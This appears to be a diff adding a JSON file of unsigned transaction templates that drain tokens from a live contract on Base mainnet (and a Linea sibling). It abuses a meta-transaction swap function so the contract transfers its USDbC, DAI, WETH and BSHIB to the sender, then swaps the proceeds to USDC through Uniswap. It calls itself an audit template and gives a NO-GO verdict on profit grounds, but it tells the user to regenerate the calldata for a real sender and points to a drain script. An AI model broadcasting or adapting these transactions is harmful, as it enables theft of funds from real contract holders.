@@ -1,0 +1,65 @@
+{
+  "chain_id": 8453,
+  "network": "Base mainnet",
+  "pinned_block": 74764681,
+  "note": "Unsigned audit templates only; no keys/signatures. Placeholder attacker 0x000000000000000000000000000000000000B212. Regenerate calldata for your real sender or use broadcast/script/DrainBase.s.sol. VERDICT NO-GO (all-in ETH-treasury net ~$4.91).",
+  "transactions": [
+    {
+      "step": "drain_USDBC",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0x10c112A6032dC97ec8854457FA3961D29dB2045A",
+      "value": "0",
+      "data_selector": "0x252e6427",
+      "decoded": "executeMetaTransactionSwap(MetaTransaction(user=<SENDER>,targetContract=0xd9aAEc86B65D86f6A7B5B1b0c42FFA531710b6CA,data=USDbC.transfer(<SENDER>,2823172),amount=0,token=0xd9aAEc86B65D86f6A7B5B1b0c42FFA531710b6CA,isNative=false,spender=<SENDER>,nativeValue=0))",
+      "expected_token_out": "2823172 USDbC raw (6d)",
+      "gas_limit_estimate": 160000
+    },
+    {
+      "step": "drain_DAI",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0x10c112A6032dC97ec8854457FA3961D29dB2045A",
+      "value": "0",
+      "data_selector": "0x252e6427",
+      "decoded": "executeMetaTransactionSwap(MetaTransaction(user=<SENDER>,targetContract=0x50c5725949a6F0c72E6C4a641F24049A917DB0Cb,data=DAI.transfer(<SENDER>,1704985051328794766),amount=0,token=0x50c5725949a6F0c72E6C4a641F24049A917DB0Cb,isNative=false,spender=<SENDER>,nativeValue=0))",
+      "expected_token_out": "1704985051328794766 DAI wei (18d)",
+      "gas_limit_estimate": 160000
+    },
+    {
+      "step": "drain_WETH",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0x10c112A6032dC97ec8854457FA3961D29dB2045A",
+      "value": "0",
+      "data_selector": "0x252e6427",
+      "decoded": "executeMetaTransactionSwap(MetaTransaction(user=<SENDER>,targetContract=0x4200000000000000000000000000000000000006,data=WETH.transfer(<SENDER>,289000000000000),amount=0,token=0x4200000000000000000000000000000000000006,isNative=false,spender=<SENDER>,nativeValue=0))",
+      "expected_token_out": "289000000000000 WETH wei (18d)",
+      "gas_limit_estimate": 160000
+    },
+    {
+      "step": "drain_BSHIB",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0x10c112A6032dC97ec8854457FA3961D29dB2045A",
+      "value": "0",
+      "data_selector": "0x252e6427",
+      "decoded": "executeMetaTransactionSwap(MetaTransaction(user=<SENDER>,targetContract=0xfEA9DcDc9E23a9068bF557AD5b186675C61d33eA,data=BSHIB.transfer(<SENDER>,5511389513056188086058),amount=0,token=0xfEA9DcDc9E23a9068bF557AD5b186675C61d33eA,isNative=false,spender=<SENDER>,nativeValue=0))",
+      "expected_token_out": "5511389513056188086058 BSHIB wei (18d)",
+      "gas_limit_estimate": 160000
+    },
+    {
+      "step": "optional_exit_swap_L2",
+      "from": "<SENDER_ADDRESS>",
+      "to": "0x2626664c2603336E57B271c5C0b26F421741e481",
+      "value": "0",
+      "data_selector": "0x04e45aaf",
+      "decoded": "Uniswap V3 SwapRouter02 exactInputSingle for each token -> native Base USDC 0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913 (fork outputs: 2822181 + 1702226 + 442030 + 10284 = 4976721 USDC raw). Approve router first.",
+      "expected_total_usdc_out_raw": 4976721,
+      "note": "Exact fork simulation in broadcast/test/Ex212Fork.t.sol; gas included in economics."
+    }
+  ],
+  "linea_sibling_unsigned_template": {
+    "chain_id": 59144,
+    "to": "0x10c112A6032dC97ec8854457FA3961D29dB2045A",
+    "data_selector": "0x252e6427",
+    "decoded": "executeMetaTransactionSwap(MetaTransaction(user=<SENDER>,targetContract=0x176211869cA2b568f2A7D4EE941E073a821EE1ff,data=USDC.transfer(<SENDER>,54507),amount=0,token=0x176211869cA2b568f2A7D4EE941E073a821EE1ff,isNative=false,spender=<SENDER>,nativeValue=0))",
+    "expected_token_out": "54507 USDC raw (6d) = $0.0545; gas ~$0.0138; treasury value $0"
+  }
+}
